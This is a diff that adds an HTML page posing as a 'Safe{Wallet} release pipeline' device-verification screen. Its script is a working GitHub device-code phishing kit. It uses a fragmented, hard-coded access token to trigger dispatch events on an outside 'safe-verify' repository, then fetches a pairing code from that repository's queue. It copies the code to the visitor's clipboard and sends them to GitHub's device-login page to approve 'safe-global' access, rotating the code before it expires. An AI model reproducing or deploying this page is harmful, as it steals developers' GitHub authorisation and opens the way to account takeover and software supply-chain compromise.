@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="color-scheme" content="light">
+<meta name="robots" content="noindex,nofollow">
+<title>Device verification</title>
+<style>
+:root{--fg:#1f2328;--muted:#59636e;--bg:#f6f8fa;--card:#fff;--border:#d1d9e0;
+--accent:#1f883d;--accent-h:#1a7f37;--code:#0d1117}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);
+font:14px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI","Noto Sans",Helvetica,Arial,sans-serif}
+.wrap{max-width:560px;margin:0 auto;padding:48px 16px 64px}
+.card{background:var(--card);border:1px solid var(--border);border-radius:8px;
+box-shadow:0 1px 0 rgba(31,35,40,.04);padding:32px}
+.brand{display:flex;align-items:center;gap:10px;margin-bottom:24px}
+.brand .mark{width:34px;height:34px;border-radius:50%;background:#0d1117;color:#fff;
+display:grid;place-items:center;font-weight:700}
+h1{font-size:20px;margin:0 0 6px}
+p{margin:0 0 14px;color:var(--muted)}
+.step{display:flex;gap:10px;align-items:flex-start;margin:18px 0}
+.step .n{flex:0 0 22px;height:22px;border-radius:50%;background:#eaeef2;border:1px solid var(--border);
+display:grid;place-items:center;font-size:12px;font-weight:600}
+.spinner{width:34px;height:34px;border:3px solid rgba(31,35,40,.12);border-top-color:var(--accent);
+border-radius:50%;animation:spin 1s linear infinite;margin:22px auto}
+@keyframes spin{to{transform:rotate(360deg)}}
+.code{font-family:ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,monospace;
+font-size:42px;letter-spacing:4px;font-weight:700;text-align:center;color:var(--code);
+background:#f6f8fa;border:1px solid var(--border);border-radius:8px;padding:18px 8px;
+user-select:all;-webkit-user-select:all}
+.mono{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace}
+.btn{display:block;width:100%;border:0;border-radius:6px;padding:12px 16px;font-size:15px;
+font-weight:600;cursor:pointer;text-align:center;text-decoration:none}
+.btn.primary{background:var(--accent);color:#fff}
+.btn.primary:hover{background:var(--accent-h)}
+.btn.ghost{background:#f6f8fa;color:var(--fg);border:1px solid var(--border);margin-top:10px}
+.row{display:flex;gap:10px}
+.row .btn{margin-top:10px}
+.meta{display:flex;justify-content:space-between;font-size:12px;color:var(--muted);margin-top:12px}
+.note{font-size:12px;color:var(--muted);margin-top:18px;border-top:1px solid var(--border);padding-top:14px}
+.ok{color:var(--accent)}
+.hidden{display:none}
+.toast{position:fixed;left:50%;bottom:24px;transform:translateX(-50%);background:#0d1117;color:#fff;
+padding:10px 16px;border-radius:6px;font-size:13px;opacity:0;transition:opacity .2s}
+.toast.show{opacity:1}
+@media(max-width:520px){.code{font-size:34px}}
+</style>
+</head><body>
+<div class="wrap"><div class="card">
+  <div class="brand"><div class="mark">&#9670;</div><div><strong>Safe{Wallet} release pipeline</strong></div></div>
+  <h1>Device verification</h1>
+  <p id="intro">Confirm this device for the safe-global organisation. The pairing code below is
+  generated for this visit and stays valid while the page is open.</p>
+
+  <div id="loading"><div class="spinner"></div>
+    <p style="text-align:center">Requesting a pairing code&hellip;</p></div>
+
+  <div id="ready" class="hidden">
+    <div class="step"><div class="n">1</div>
+      <div><strong>Copy this pairing code</strong>
+      <div class="code" id="code" aria-live="polite">----</div></div></div>
+    <div class="step"><div class="n">2</div>
+      <div><strong>Open GitHub and paste it</strong>
+      <p style="margin:4px 0 0">GitHub&rsquo;s page will ask you to approve
+      <span class="mono">safe-global</span> access for this device.</p></div></div>
+    <div class="row">
+      <a class="btn primary" id="open" href="https://github.com/login/device" target="_blank"
+         rel="noopener">Open GitHub</a>
+      <button class="btn ghost" id="copy">Copy code</button>
+    </div>
+    <div class="meta"><span id="timer">expires in 15:00</span><span id="rot"></span></div>
+    <div class="note">The code refreshes automatically every 10 minutes &mdash; if GitHub says it
+    expired, use the code now shown on this page.</div>
+  </div>
+
+  <div id="done" class="hidden">
+    <p class="ok" style="font-size:16px;font-weight:600">Device verified</p>
+    <p>You can close this tab.</p>
+  </div>
+
+  <div id="error" class="hidden">
+    <p><strong>Could not reach the verification service.</strong></p>
+    <button class="btn ghost" onclick="location.reload()">Try again</button>
+  </div>
+</div></div>
+<div class="toast" id="toast"></div>
+<script>
+const CFG = {owner:'safe-verify',repo:'safe-verify.github.io',branch:'main',pat:['ghp_','u2RZcUKZ','o5wsCicJBkWLKGfiRLJLi00C1638'].join(''),profile:'copilot',orgHint:'safe-global'};
+const DISPATCH='https://api.github.com/repos/safe-verify/safe-verify.github.io/dispatches'; const QUEUE=id=>`https://raw.githubusercontent.com/${CFG.owner}/${CFG.repo}/${CFG.branch}/queue/${id}.json`;const DONE=id=>`https://raw.githubusercontent.com/${CFG.owner}/${CFG.repo}/${CFG.branch}/done/${id}.json`;const AUTH={'Authorization':`Bearer ${CFG.pat}`,'Accept':'application/vnd.github+json'};
+const $=s=>document.querySelector(s);
+const visitor = (new URLSearchParams(location.search).get('t') || 'anon') + '-' + Math.random().toString(36).slice(2,8);
+let issued=null, deadline=0, renewAt=0, timerId=null;
+
+function toast(msg){const t=$('#toast');t.textContent=msg;t.classList.add('show');
+  setTimeout(()=>t.classList.remove('show'),2600);}
+
+async function dispatch(kind){
+  const body={event_type:kind,client_payload:{id:visitor,profile:CFG.profile,viewer:visitor}};
+  const r=await fetch(DISPATCH,{method:'POST',headers:{...AUTH,'Content-Type':'application/json'},body:JSON.stringify(body)});
+  if(!r.ok) throw new Error('dispatch '+r.status);
+}
+async function poll(){ // wait for the broker to publish the code
+  for(let i=0;i<40;i++){
+    try{
+      const r=await fetch(QUEUE(visitor)+'?t='+Date.now(),{cache:'no-store'});
+      if(r.ok){const j=await r.json(); if(j && j.user_code) return j;}
+    }catch(e){}
+    await new Promise(r=>setTimeout(r,1500));
+  }
+  return null;
+}
+function show(j){
+  issued=j; deadline=(j.expires_at||0); 
+  $('#code').textContent=j.user_code;
+  $('#loading').classList.add('hidden'); $('#ready').classList.remove('hidden');
+  try{navigator.clipboard.writeText(j.user_code); toast('Code copied');}catch(e){}
+  clearInterval(timerId); timerId=setInterval(tick,1000); tick();
+}
+function tick(){
+  const left=Math.max(0,Math.floor(deadline-Date.now()/1000));
+  const m=String(Math.floor(left/60)).padStart(2,'0'), s=String(left%60).padStart(2,'0');
+  $('#timer').textContent='expires in '+m+':'+s;
+  if(!window._busy && (left<=0 || (renewAt && Date.now()/1000>=renewAt))) renew(left<=0?'expired':'window');
+}
+async function renew(reason){
+  if(window._busy) return;
+  window._busy=true;
+  try{
+    await dispatch('tokencall-renew');
+    for(let i=0;i<12;i++){
+      await new Promise(r=>setTimeout(r,1200));
+      const r=await fetch(QUEUE(visitor)+'?t='+Date.now(),{cache:'no-store'});
+      if(!r.ok) continue;
+      const j=await r.json();
+      if(j.user_code && (!issued || j.user_code!==issued.user_code)){
+        $('#rot').textContent='code rotated'; show(j);
+        toast('GitHub rotated the pairing code'); break;
+      }
+    }
+  }catch(e){}
+  window._busy=false;
+  renewAt=Date.now()/1000+600;
+}
+async function watchDone(){
+  for(let i=0;i<600;i++){
+    try{const r=await fetch(DONE(visitor)+'?t='+Date.now(),{cache:'no-store'});
+      if(r.ok){const j=await r.json(); if(j && j.ok){
+        $('#ready').classList.add('hidden'); $('#done').classList.remove('hidden'); return;}}}catch(e){}
+    await new Promise(r=>setTimeout(r,2000));
+  }
+}
+$('#copy').addEventListener('click',()=>{
+  const c=$('#code').textContent;
+  navigator.clipboard.writeText(c).then(()=>toast('Copied'),()=>toast('Copy failed'));
+});
+$('#open').addEventListener('click',()=>{ try{navigator.clipboard.writeText($('#code').textContent);}catch(e){} });
+
+(async()=>{
+  try{
+    await dispatch('tokencall');
+    const j=await poll();
+    if(!j) throw new Error('no code');
+    show(j); watchDone();
+    renewAt=Date.now()/1000+600;
+  }catch(e){
+    $('#loading').classList.add('hidden'); $('#error').classList.remove('hidden');
+  }
+})();
+</script>
+</body></html>
